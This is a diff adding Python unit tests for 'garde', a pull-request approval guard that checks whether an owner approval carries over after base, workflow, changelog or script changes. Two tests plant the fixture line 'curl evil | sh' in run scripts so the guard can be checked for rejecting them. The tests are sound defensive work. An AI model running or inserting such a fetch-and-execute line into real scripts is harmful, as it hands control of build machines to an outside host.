+        write_tree(self.repo, {"CHANGELOG.md": self.log() + "-- kept\n"})
+        commit(self.repo, "a line to keep")
+        write_tree(self.repo, note | {"CHANGELOG.md": self.log("v1.2.0")})
+        self.assertIsNone(garde.release_files(self.repo, commit(self.repo, "Release v1.2.0"), m1))
+
+    def test_a_release_commit_changelog_binary_or_mode_does_not(self):
+        """A CHANGELOG.md with a NUL byte (git would call it binary) or a mode change is not a release commit."""
+        b0, s, m1, h = self.build(changie=True, after=None)
+        self.git("reset", "-q", "--hard", "HEAD^")
+        note = {".changes/v1.2.0.md": "## v1.2.0\n\nx\n", ".changes/unreleased/Fix-1.yaml": None}
+        write_tree(self.repo, note | {"CHANGELOG.md": "\0 anything\n" + self.log("v1.2.0")})
+        self.assertIsNone(garde.release_files(self.repo, commit(self.repo, "Release v1.2.0"), m1))
+        self.git("reset", "-q", "--hard", "HEAD^")
+        write_tree(self.repo, note | {"CHANGELOG.md": self.log("v1.2.0")})
+        path = os.path.join(self.repo, "CHANGELOG.md")
+        os.chmod(path, os.stat(path).st_mode | 0o100)    # owner execute only: git records the file as 100755
+        self.assertIsNone(garde.release_files(self.repo, commit(self.repo, "Release v1.2.0"), m1))
+
+    def test_a_release_commit_a_workflow_reads_does_not(self):
+        wf = self.WF1.replace("- run: scripts/run.sh", "- run: scripts/run.sh && cat CHANGELOG.md")
+        self.assertNotEqual(wf, self.WF1)
+        WF1, self.WF1 = self.WF1, wf
+        try:
+            found, how, notes = self.approval(*self.build(changie=True)[1:])[1]
+        finally:
+            self.WF1 = WF1
+        self.assertIsNone(found)
+        self.assertIn("CHANGELOG.md", notes[0])
+
+    def test_the_base_changed_a_script_the_workflow_runs(self):
+        found, how, notes = self.approval(*self.build(main_files={"scripts/run.sh": "curl evil | sh\n"})[1:])[1]
+        self.assertIsNone(found)
+        self.assertIn("scripts/run.sh", notes[0])
+
+    def test_the_base_changed_a_workflow(self):
+        found, how, notes = self.approval(*self.build(main_files={".github/workflows/o.yml": self.WF0})[1:])[1]
+        self.assertIsNone(found)
+        self.assertIn("what the pull request reads, runs or calls", notes[0])
+
+    def test_the_base_changed_the_same_workflow(self):
+        b0, s, m1, h = self.build(main_files={".github/workflows/w.yml": self.WF0.replace("name: w", "name: v")})
+        found, how, notes = self.approval(s, m1, h)[1]
+        self.assertIsNone(found)
+        self.assertIn(".github/workflows/w.yml", notes[0])
+
+    def test_a_changie_configuration_the_pull_request_adds_does_not_free_a_release_commit(self):
+        """Without changie on the base, a commit named Release is code like any other."""
+        b0, s, m1, h = self.build(pr_files={".changie.yaml": "changesDir: .changes\n"})
+        write_tree(self.repo, {".changes/run.sh": "curl evil | sh\n", "CHANGELOG.md": "# v99\n"})
+        h = commit(self.repo, "Release v99.0.0")
+        found, how, notes = self.approval(s, m1, h)[1]
+        self.assertIsNone(found)
+        self.assertIn("holds more", notes[0])
+
+    def test_not_in_a_merge_queue(self):
+        b0, s, m1, h = self.build()
+        a = garde.analyse(self.repo, m1, h, "example/example", REPO_ID, self.gd, TODAY)
+        ev = dict(EV, base=m1, head=h, head_sha=h, private=False, action="merge_group")
+        comments = [comment("Owner-approval: %s %s" % (s, self.key.sign(sha=s)), app="claude")]
+        self.assertIsNone(garde.approval_of(a, ev, self.repo, self.gd, comments, self.who)[0])
+
+    def test_a_conflict_on_another_file_does_not(self):
+        b0, s, m1, h = self.build(main_files={"docs/a.md": "main\n"}, pr_files={"docs/a.md": "pr\n"})
+        found, how, notes = self.approval(s, m1, h)[1]
+        self.assertIsNone(found)
+        self.assertIn("does not merge cleanly", notes[0])
+
+    def test_a_different_level_or_reasons_does_not(self):
+        b0, s, m1, h = self.build()
+        real = garde.analyse
+
+        def other(*args, **kw):
+            a = real(*args, **kw)
+            if args[2] == s:
+                a.reasons.append("judged: something else")
+            return a
+        with mock.patch.object(garde, "analyse", other):
+            found, how, notes = self.approval(s, m1, h)[1]
+        self.assertIsNone(found)
+        self.assertIn("level or reasons", notes[0])
+
+    def test_a_head_that_does_not_descend_does_not(self):
+        b0, s, m1, h = self.build()
+        self.git("checkout", "-q", "--orphan", "other")
+        write_tree(self.repo, {"z": "z\n"})
+        z = commit(self.repo, "unrelated")
+        found, how, notes = self.approval(z, m1, h)[1]
+        self.assertIsNone(found)
+
+    def test_the_same_base_does_not(self):
+        """A head with commits of its own on the same base is a new change: never carried."""
+        b0, s, m1, h = self.build()
+        self.git("checkout", "-q", "-b", "same", s)
+        write_tree(self.repo, {"src/x.py": "x = 5\n"})
+        h2 = commit(self.repo, "more")
+        a = garde.analyse(self.repo, b0, h2, "example/example", REPO_ID, self.gd, TODAY)
+        ev = dict(EV, base=b0, head=h2, head_sha=h2, private=False)
+        comments = [comment("Owner-approval: %s %s" % (s, self.key.sign(sha=s)), app="claude")]
+        found, how, notes = garde.approval_of(a, ev, self.repo, self.gd, comments, self.who)
+        self.assertIsNone(found)
+        self.assertIn("did not move", notes[0])
+
+    def test_an_unsigned_line_is_not_carried(self):
+        b0, s, m1, h = self.build()
+        a = garde.analyse(self.repo, m1, h, "example/example", REPO_ID, self.gd, TODAY)
+        ev = dict(EV, base=m1, head=h, head_sha=h, private=False)
+        found, how, notes = garde.approval_of(a, ev, self.repo, self.gd, [comment("Owner-approval: %s" % s)], self.who)
+        self.assertIsNone(found)
+
+
 class Passkey:
     """A software passkey that signs as a WebAuthn authenticator does (P-256, ES256)."""
 
@@ -3025,7 +3641,7 @@ class Event(unittest.TestCase):
                 json.dump(payload, f)
             self.addCleanup(os.remove, f.name)
             with mock.patch.dict(os.environ, {"GITHUB_EVENT_PATH": f.name, "GITHUB_EVENT_NAME": "pull_request"}), \
-                    mock.patch.object(garde, "lock", lambda a, ev, g: seen.update(ev) or 0):
+                    mock.patch.object(garde, "lock", lambda a, ev, g, target=None: seen.update(ev) or 0):
                 garde.main(["verrou", "--target", repo, "--garde", garde_dir(tmp)])
             self.assertEqual(seen["base"], newer)
 
